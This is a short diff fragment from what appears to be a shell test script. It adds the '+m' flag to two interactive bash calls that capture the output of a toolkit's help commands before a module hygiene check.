-    out_u36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsusage triage" </dev/null 2>&1)
-    out_h36=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsfp -h" </dev/null 2>&1)
+    out_u36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsusage triage" </dev/null 2>&1)
+    out_h36=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TK_ISO/load_toolkit.sh' >/dev/null 2>&1; nsfp -h" </dev/null 2>&1)
     hyg_bad=0
     for mf in "$TARGET_DIR/load_toolkit.sh" "$TARGET_DIR"/[0-9][0-9]_*.sh; do
         [ -f "$mf" ] || continue
